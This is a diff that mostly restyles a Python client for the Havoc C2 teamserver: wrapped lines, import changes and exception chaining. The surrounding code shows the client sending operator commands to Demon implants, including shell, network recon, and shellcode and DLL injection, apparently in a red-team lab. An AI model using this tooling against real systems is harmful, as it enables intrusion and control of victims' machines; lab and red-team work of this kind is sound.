@@ -31,8 +31,9 @@ import os
 import ssl
 import time
 import uuid
+from collections.abc import Callable
 from pathlib import Path
-from typing import Any, Callable
+from typing import Any
 
 import websockets
 
@@ -96,7 +97,8 @@ PROC_SUBCOMMAND_SHELL = 4
 #: its CommandSend.cc frame and the daemon-side switch in
 #: teamserver/pkg/agent/demons.go, so the portal can offer the whole Demon
 #: vocabulary instead of just `shell`. Entries flagged "verified" ran live
-#: against a real Demon on the lab target (see Doc/internal/CAPABILITY-MATRIX.md §4.3); the rest have correct
+#: against a real Demon on the lab target (see Doc/internal/CAPABILITY-MATRIX.md
+#: §4.3); the rest have correct
 #: source-derived shapes but no live run yet.
 #: NOTE: the daemon's FS switch has NO "ls" case — console `ls` sends
 #: SubCommand "dir". An earlier portal build sent "ls" and only appeared to
@@ -154,7 +156,10 @@ COMMANDS: dict[str, dict[str, Any]] = {
                            "config <key> <true|false|value>",
                    "verified": True},
     "screenshot": {"cmd": CMD_SCREENSHOT,
-                   "help": "Capture screenshot (fails cleanly with no desktop: ws01 service session has none; needs an interactive logon)",
+                   "help": (
+                       "Capture screenshot (fails cleanly with no desktop: "
+                       "ws01 service session has none; needs an interactive logon)"
+                   ),
                    "verified": False},
     "net":        {"cmd": CMD_NET,
                    "help": "Net recon: domain | computers | sessions | shares | "
@@ -318,7 +323,10 @@ class HavocClient:
         self.host = host
         self.port = port
         self.user = user or os.environ.get("HAVOC_USER", HAVOC_USER)
-        self.password = password if password is not None else os.environ.get("HAVOC_OPERATOR_PASSWORD", "")
+        self.password = (
+            password if password is not None
+            else os.environ.get("HAVOC_OPERATOR_PASSWORD", "")
+        )
         ca_file = os.environ.get("HAVOC_CA_FILE", "/trust/havoc/havoc.crt")
         self.ssl_ctx = ssl.create_default_context(
             cafile=ca_file if Path(ca_file).is_file() else None
@@ -390,7 +398,8 @@ class HavocClient:
         """
         if not self.password:
             raise BackendError(
-                "HAVOC_OPERATOR_PASSWORD is unset; run docker-bootstrap.sh or configure it in Docker/.env"
+                "HAVOC_OPERATOR_PASSWORD is unset; run docker-bootstrap.sh or "
+                "configure it in Docker/.env"
             )
         try:
             async with websockets.connect(self._url(), ssl=self.ssl_ctx,
@@ -413,7 +422,7 @@ class HavocClient:
                         raw = await asyncio.wait_for(
                             ws.recv(), timeout=min(idle_timeout, 0.5) if
                             (max_collect and authenticated) else idle_timeout)
-                    except asyncio.TimeoutError:
+                    except TimeoutError as exc:
                         if authenticated and not request_sent:
                             # The server is idle but we still owe it a request.
                             request_sent = True
@@ -424,7 +433,7 @@ class HavocClient:
                         raise BackendError(
                             "havoc: no reply to the login frame within "
                             f"{idle_timeout}s (wrong user/password, or the "
-                            "teamserver rejected the connection)")
+                            "teamserver rejected the connection)") from exc
 
                     try:
                         msg = json.loads(raw)
@@ -465,8 +474,7 @@ class HavocClient:
                 return None
         except BackendError:
             raise
-        except (OSError, ssl.SSLError, websockets.WebSocketException,
-                asyncio.TimeoutError) as exc:
+        except (TimeoutError, OSError, ssl.SSLError, websockets.WebSocketException) as exc:
             raise BackendError(f"havoc: connection failed: {exc}") from exc
 
     async def login_and_scan(self) -> dict[str, Any]:
@@ -702,7 +710,7 @@ class HavocClient:
             try:
                 content = open(path, "rb").read()
             except OSError as exc:
-                raise BackendError(f"havoc: cannot read BOF {path}: {exc}")
+                raise BackendError(f"havoc: cannot read BOF {path}: {exc}") from exc
             extra = {"FunctionName": bits[1] if len(bits) > 1 else "go",
                      "Binary": base64.b64encode(content).decode(),
                      "Arguments": self._b64(bits[2] if len(bits) > 2 else ""),
@@ -717,7 +725,7 @@ class HavocClient:
                 content = open(bits[0], "rb").read()
             except OSError as exc:
                 raise BackendError(
-                    f"havoc: cannot read assembly {bits[0]}: {exc}")
+                    f"havoc: cannot read assembly {bits[0]}: {exc}") from exc
             extra = {"Binary": base64.b64encode(content).decode(),
                      "Arguments": bits[1] if len(bits) > 1 else ""}
         elif cmd_id == CMD_INJECT_SHELLCODE:
@@ -738,7 +746,7 @@ class HavocClient:
                     content = open(path, "rb").read()
                 except OSError as exc:
                     raise BackendError(
-                        f"havoc: cannot read shellcode {path}: {exc}")
+                        f"havoc: cannot read shellcode {path}: {exc}") from exc
                 extra = {"Way": "Inject", "Technique": tech,
                          "Binary": base64.b64encode(content).decode(),
                          "Arguments": "", "PID": pid, "Arch": arch}
@@ -752,7 +760,7 @@ class HavocClient:
                     content = open(bits[0], "rb").read()
                 except OSError as exc:
                     raise BackendError(
-                        f"havoc: cannot read shellcode {bits[0]}: {exc}")
+                        f"havoc: cannot read shellcode {bits[0]}: {exc}") from exc
                 extra = {"Way": ("Spawn" if name == "shellcode-spawn"
                                  else "Execute"),
                          "Technique": tech,
@@ -766,7 +774,8 @@ class HavocClient:
             try:
                 content = open(bits[0], "rb").read()
             except OSError as exc:
-                raise BackendError(f"havoc: cannot read DLL {bits[0]}: {exc}")
+                raise BackendError(
+                    f"havoc: cannot read DLL {bits[0]}: {exc}") from exc
             extra = {"Binary": base64.b64encode(content).decode(),
                      "Arguments": self._b64(bits[1] if len(bits) > 1 else "")}
         elif cmd_id == CMD_INJECT_DLL:
@@ -780,7 +789,7 @@ class HavocClient:
                 content = open(bits[1], "rb").read()
             except OSError as exc:
                 raise BackendError(
-                    f"havoc: cannot read DLL {bits[1]}: {exc}")
+                    f"havoc: cannot read DLL {bits[1]}: {exc}") from exc
             extra = {"Binary": base64.b64encode(content).decode(),
                      "Arguments": bits[2] if len(bits) > 2 else "",
                      "PID": bits[0]}
